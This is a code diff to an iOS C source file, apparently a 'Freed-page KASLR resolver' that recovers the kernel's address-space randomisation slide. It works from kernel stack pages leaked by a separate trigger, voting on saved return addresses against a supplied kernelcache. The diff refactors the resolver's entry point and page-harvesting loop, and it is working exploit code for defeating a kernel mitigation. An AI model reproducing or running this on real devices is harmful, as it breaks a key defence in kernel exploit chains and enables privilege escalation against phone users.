@@ -1,11 +1,10 @@
 /* Freed-page KASLR resolver by @ecc521 (https://x.com/ecc521).
  *
  * kaslr_slide: recover the kernel's KASLR slide from the pages the trigger
- * in leak.c returns, as the user running it. iOS only; the app builds this
- * file with -Dmain=kslide_main.
+ * in leak.c returns, as the user running it. iOS only.
  *
  * Every address that follows a call instruction in __TEXT_EXEC of the
- * kernelcache the app bundles (KSLIDE_KC) is a static candidate return
+ * exact kernelcache supplied by the app is a static candidate return
  * address. Kernel stacks are the only kernel memory that reaches the free page
  * list unzeroed with return addresses in it (zone elements are zeroed on
  * free): threads park in a pipe read so each holds its stack, are released
@@ -15,7 +14,6 @@
  * frame-record chain, and each saved return address in one votes for
  * (address - candidate). The slide they agree on is the answer.
  *
- * Exit 0 with the slide, 1 if none was found within the time budget.
  */
 #define _DARWIN_C_SOURCE
 #include "kaslr_slide.h"
@@ -247,31 +245,23 @@ static int kc_is_running(const char* want_uuid) {
     return memmem(kc, kc_len, ver, strnlen(ver, sizeof ver)) != NULL;
 }
 
-/* An app cannot read the device's own kernelcache, so the app bundles the
- * public one for the build and names it in KSLIDE_KC. A candidate set built
- * from a kernel that is not running never agrees on anything, so the cache has
- * to be the running build's. */
-static int kc_load(void) {
+/* An app cannot read the device's own kernelcache, so it supplies the public
+ * file for the exact build. A candidate set from another build cannot agree
+ * on a slide, so the UUID or kernel version must match before grooming. */
+static int kc_load(const char* path) {
     char want[64] = "";
     size_t wl = sizeof want;
 
     if (sysctlbyname("kern.uuid", want, &wl, NULL, 0)) want[0] = 0;
-    const char* named = getenv("KSLIDE_KC");
-    if (!named) {
-        fprintf(stderr,
-                "KSLIDE_KC is not set: no kernelcache to build the "
-                "candidate set from\n");
-        return -1;
-    }
-    if (kc_try(named)) {
-        fprintf(stderr, "cannot parse the kernelcache at %s\n", named);
+    if (kc_try(path)) {
+        fprintf(stderr, "cannot parse the kernelcache at %s\n", path);
         return -1;
     }
     if (!kc_is_running(want)) {
         fprintf(stderr,
                 "%s carries com.apple.kernel %s, which is not the "
                 "running kernel (kern.uuid %s): wrong build\n",
-                named, kc_uuid, want[0] ? want : "unreadable, kern.version not found in it");
+                path, kc_uuid, want[0] ? want : "unreadable, kern.version not found in it");
         kc_release();
         return -1;
     }
@@ -656,11 +646,11 @@ static void scan_page(const unsigned char* pg) {
 
 /* ------------------------------------------------------------- harvest */
 
-/* Cut each trigger's buffer back into the kernel pages it came from, using
- * leak_kpage_off, and scan the ones holding bytes the target never held. */
+/* The trigger returns four aligned 16 KiB pages. Scan only pages containing
+ * bytes that the compressed file did not supply itself. */
 static void* harvest(void* v) {
     (void)v;
-    unsigned char* buf = malloc(leak_cap);
+    unsigned char* buf = malloc(TerminusLeakSize);
     static unsigned char pg[KPAGE];
     if (!buf) {
         g_stop = 2;
@@ -668,7 +658,7 @@ static void* harvest(void* v) {
     }
     long missed = 0;
     while (!g_stop) {
-        memset(buf, 0, leak_cap);
+        memset(buf, 0, TerminusLeakSize);
         ssize_t got = leak_once(buf);
         if (got == -2 || (got < 0 && ++missed > 100000)) {
             g_stop = 2;
@@ -676,17 +666,16 @@ static void* harvest(void* v) {
         }
         if (got < 0) continue;
         missed = 0;
-        size_t n = (size_t)got, k = leak_kpage_off % KPAGE;
+        size_t n = (size_t)got;
         pthread_mutex_lock(&g_lock);
         g_runs++;
-        for (size_t s = 0; s < n + k; s += KPAGE) {
-            size_t lo = s > k ? s - k : 0, hi = s + KPAGE - k;
-            if (hi > n) hi = n;
+        for (size_t lo = 0; lo < n; lo += KPAGE) {
+            size_t hi = MIN(lo + KPAGE, n);
             int foreign = 0;
             for (size_t i = lo; i < hi && !foreign; i++) foreign = !leak_expected(buf, i);
             if (!foreign) continue;
             memset(pg, 0, KPAGE);
-            memcpy(pg + (lo + k - s), buf + lo, hi - lo);
+            memcpy(pg, buf + lo, hi - lo);
             g_pages++;
             scan_page(pg);
         }
@@ -698,17 +687,7 @@ static void* harvest(void* v) {
 
 /* ---------------------------------------------------------------- main */
 
-static int kslide_main(int argc, char** argv) {
-    double budget = 600;
-    int a = 1;
-    if (a + 1 < argc && !strcmp(argv[a], "-t")) {
-        budget = atof(argv[a + 1]);
-        a += 2;
-    }
-    if (a >= argc) {
-        fprintf(stderr, "usage: %s [-t seconds] %s\n", argv[0], leak_usage);
-        return 2;
-    }
+static int kslide_run(const char* kernelcachePath, const char* writableDirectory, double budget) {
     unsigned kss = sysctl_u32("kern.stack_size"); /* 0: not readable here */
     if (sysctl_u32("hw.pagesize") != KPAGE || (kss && kss != KPAGE)) {
         fprintf(stderr,
@@ -729,7 +708,7 @@ static int kslide_main(int argc, char** argv) {
     printf("[*] iOS %s (%s), uid %d\n", ver, build, (int)getuid());
 
     kslide_kc_unusable = 0;
-    if (kc_load()) {
+    if (kc_load(kernelcachePath)) {
         kslide_kc_unusable = 1;
         return 2;
     }
@@ -760,7 +739,7 @@ static int kslide_main(int argc, char** argv) {
         "return addresses\n",
         kc_path, kc_uuid, ra_n);
 
-    int rc = leak_setup(argc - a, argv + a);
+    int rc = leak_setup(writableDirectory);
     if (rc) {
         g_trigger_unavailable = 1;
         return rc;
@@ -840,7 +819,7 @@ static int kslide_main(int argc, char** argv) {
             printf(
                 "    %6.1fs  %llu %ss  %llu pages  %llu with a frame chain  "
                 "best 0x%llx, %u votes to %u  (%d ticks, %d parks)\n",
-                elapsed, (unsigned long long)runs, leak_unit, (unsigned long long)pages, (unsigned long long)cp, (unsigned long long)best * SLIDE_ALIGN, v1, v2, g_ticks, g_parks);
+                elapsed, (unsigned long long)runs, "read", (unsigned long long)pages, (unsigned long long)cp, (unsigned long long)best * SLIDE_ALIGN, v1, v2, g_ticks, g_parks);
             last = now();
         }
     }
@@ -903,17 +882,7 @@ KSLideStatus kslide_resolve(const char* kernelcachePath, const char* writableDir
     }
     if (timeoutSeconds == 0) timeoutSeconds = 60;
     if (timeoutSeconds > 600) timeoutSeconds = 600;
-    if (setenv("KSLIDE_KC", kernelcachePath, 1) != 0) {
-        snprintf(g_reason, sizeof g_reason, "cannot select kernelcache: %s", strerror(errno));
-        g_log_callback = NULL;
-        g_log_context = NULL;
-        return KSLideStatusError;
-    }
-
-    char seconds[16];
-    snprintf(seconds, sizeof seconds, "%u", timeoutSeconds);
-    char* argv[] = {"terminus-kaslr", "-t", seconds, (char*)writableDirectory, NULL};
-    int rc = kslide_main(4, argv);
+    int rc = kslide_run(kernelcachePath, writableDirectory, timeoutSeconds);
     KSLideStatus status;
     if (rc == 0) {
         *result = g_result;
